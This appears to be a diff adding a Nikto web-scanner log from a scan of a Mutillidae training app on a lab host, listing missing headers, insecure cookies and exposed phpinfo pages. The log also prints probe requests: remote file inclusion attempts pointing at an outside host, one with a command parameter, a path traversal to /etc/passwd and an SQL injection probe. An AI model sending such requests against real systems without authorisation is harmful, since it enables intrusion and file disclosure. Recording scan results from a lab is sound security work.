@@ -1,0 +1,48 @@
+- Nikto v2.5.0/
++ Target Host: 10.0.2.14
++ Target Port: 80
++ GET /mutillidae/index.php/: The anti-clickjacking X-Frame-Options header is not present. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Frame-Options: 
++ GET /mutillidae/index.php/: Uncommon header 'logged-in-user' found, with contents: .
++ GET /mutillidae/index.php/: The X-Content-Type-Options header is not set. This could allow the user agent to render the content of the site in a different fashion to the MIME type. See: https://www.netsparker.com/web-vulnerability-scanner/vulnerabilities/missing-content-type-header/: 
++ GET /mutillidae/index.php/: Cookie PHPSESSID created without the httponly flag. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Cookies: 
++ GET /mutillidae/index.php/: Cookie showhints created without the httponly flag. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Cookies: 
++ OPTIONS OPTIONS: Allowed HTTP Methods: POST, OPTIONS, HEAD, GET .
++ TQOAKZXI /: Web Server returns a valid response with junk HTTP methods which may cause false positives.
++ GET /mutillidae/index.php/horde/test.php?mode=phpinfo: Horde allows phpinfo() to be run, which gives detailed system information. See: https://www.php.net/manual/en/function.phpinfo.php: 
++ GET /mutillidae/index.php/imp/horde/test.php?mode=phpinfo: Horde allows phpinfo() to be run, which gives detailed system information. See: https://www.php.net/manual/en/function.phpinfo.php: 
++ GET /mutillidae/index.php/filemanager/filemanager_forms.php?lib_path=http://blog.cirt.net/rfiinc.txt: Some versions of PHProjekt allow remote file inclusions. See: CVE-2002-0451,https://securiteam.com/unixfocus/5PP0F1P6KS/: 
++ GET /mutillidae/index.php/exchange/lib/SESSION.INC: Outlook Web Access server allows source code to be viewed by requesting the file directly from /exchange/lib/.
++ GET /mutillidae/index.php/sips/sipssys/users/a/admin/user: SIPS v0.2.2 allows user account info (including password) to be retrieved remotely. See: https://vulners.com/exploitdb/EDB-ID:22381: 
++ GET /mutillidae/index.php/webamil/test.php?mode=phpinfo: Horde allows phpinfo() to be run, which gives detailed system information. See: https://www.php.net/manual/en/function.phpinfo.php: 
++ GET /mutillidae/index.php/_mem_bin/auoconfig.asp: LDAP information revealed via asp. See: https://github.com/sullo/advisory-archives/blob/master/RFP2201.txt: 
++ GET /mutillidae/index.php/wikihome/action/conflict.php?TemplateDir=http://blog.cirt.net/rfiinc.txt: Some versions of WikkiTikkiTavi allow external source to be included. See: CVE-2002-2106: 
++ GET /mutillidae/index.php/index.php?page=../../../../../../../../../../etc/passwd: The PHP-Nuke Rocket add-in is vulnerable to file traversal, allowing an attacker to view any file on the host. (probably Rocket, but could be any index.php).
++ GET /mutillidae/index.php/phpBB2/search.php?search_id=1\\: phpBB 2.06 search.php is vulnerable to SQL injection attack. Error page also includes full path to search.php file. See: CVE-2003-1216: 
++ GET /mutillidae/index.php/cutenews/index.php?debug: Cutenews 1.3 contains an information disclosure bug that reveals standard 'phpinfo' page output. See: https://seclists.org/fulldisclosure/2003/Dec/15: 
++ GET /mutillidae/index.php/achievo/atk/javascript/class.atkdateattribute.js.php?config_atkroot=http://blog.cirt.net/rfiinc.txt: Achievo can be made to include PHP files from another domain. Upgrade to a new version. See: CVE-2002-1435: 
++ GET /mutillidae/index.php/b2-include/b2edit.showposts.php?b2inc=http://blog.cirt.net/rfiinc.txt&cmd=ls: B2 (cafelog.com) are vulnerable to remote inclusion by redefining $b2inc to a remote PHP file. Upgrade to a version higher than b2.06pre2. This vulnerability could not be confirmed. See: OSVDB-50530: 
++ GET /mutillidae/index.php/errors/needinit.php?GALLERY_BASEDIR=http://blog.cirt.net/rfiinc.txt: Gallery 1.3.0 and below allow PHP files to be included from another domain. Upgrade to the latest version. See: OSVDB-35388: 
++ GET /mutillidae/index.php/mambo/administrator/phpinfo.php: Mambo Site Server 4.0.11 phpinfo.php script reveals system information. See: https://www.php.net/manual/en/function.phpinfo.php: 
++ GET /mutillidae/index.php/phpBB/phpinfo.php: phpBBmod contains an enhanced version of the phpinfo.php script. This should be removed as it contains detailed system information. See: https://www.php.net/manual/en/function.phpinfo.php: 
++ GET /mutillidae/index.php/modsecurity.php?inc_prefix=http://blog.cirt.net/rfiinc.txt: This phpWebSite script may allow inclusion of remote scripts by adding ?inc_prefix=http://YOURHOST/. See: CVE-2002-1135: 
++ GET /mutillidae/index.php/phpBB2/includes/db.php?phpbb_root_path=http://blog.cirt.net/rfiinc.txt: Some versions of db.php from phpBB2 allow remote file inclusions. Verify the current version is running. See: CVE-2002-0473: 
++ GET /mutillidae/index.php/photo_album/apa_phpinclude.inc.php?apa_module_basedir=http://blog.cirt.net/rfiinc.txt: Atomic Photo Album could allow remote source inclusion. See: CVE-2005-2413: 
++ GET /mutillidae/index.php/gallery/captionator.php?GALLERY_BASEDIR=http://blog.cirt.net/rfiinc.txt: Gallery 1.1 through 1.3.0 contains a flaw that could allow remote attackers to include remote PHP via the GALLERY_BASEDIR variable. See: CVE-2002-1412: 
++ GET /mutillidae/index.php/gallery/errors/configmode.php?GALLERY_BASEDIR=http://blog.cirt.net/rfiinc.txt: Gallery 1.1 through 1.3.0 contains a flaw that could allow remote attackers to include remote PHP via the GALLERY_BASEDIR variable. See: CVE-2002-1412: 
++ GET /mutillidae/index.php/gallery/errors/reconfigure.php?GALLERY_BASEDIR=http://blog.cirt.net/rfiinc.txt: Gallery 1.1 through 1.3.0 contains a flaw that could allow remote attackers to include remote PHP via the GALLERY_BASEDIR variable. See: CVE-2002-1412: 
++ GET /mutillidae/index.php/gallery/errors/unconfigured.php?GALLERY_BASEDIR=http://blog.cirt.net/rfiinc.txt: Gallery 1.1 through 1.3.0 contains a flaw that could allow remote attackers to include remote PHP via the GALLERY_BASEDIR variable. See: CVE-2002-1412: 
++ GET /mutillidae/index.php/?=PHPB8B5F2A0-3C92-11d3-A3A9-4C7B08C10000: PHP reveals potentially sensitive information via certain HTTP requests that contain specific QUERY strings. See: OSVDB-12184: 
++ GET /mutillidae/index.php/helperfunction.php?includedir=http://blog.cirt.net/rfiinc.txt: phpAdsNew or SIPS helperfunction.php maybe vulnerable to remote file inclusion. See: CVE-2001-1054: 
++ GET /mutillidae/index.php/htmltonuke.php?filnavn=http://blog.cirt.net/rfiinc.txt: HTMLtoNuke filnavn variable allows remote file inclusion. See: CVE-2006-0308: 
++ GET /mutillidae/index.php/phpinfo.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/phpinfo.php3: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/test.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/info.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/index.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/php_info.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/test/phpinfo.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/test/phpinfo.php3: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/test/test.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/test/info.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/test/index.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
++ GET /mutillidae/index.php/test/php_info.php: PHP is installed, and a test script which runs phpinfo() was found. This gives a lot of system information. See: CWE-552: 
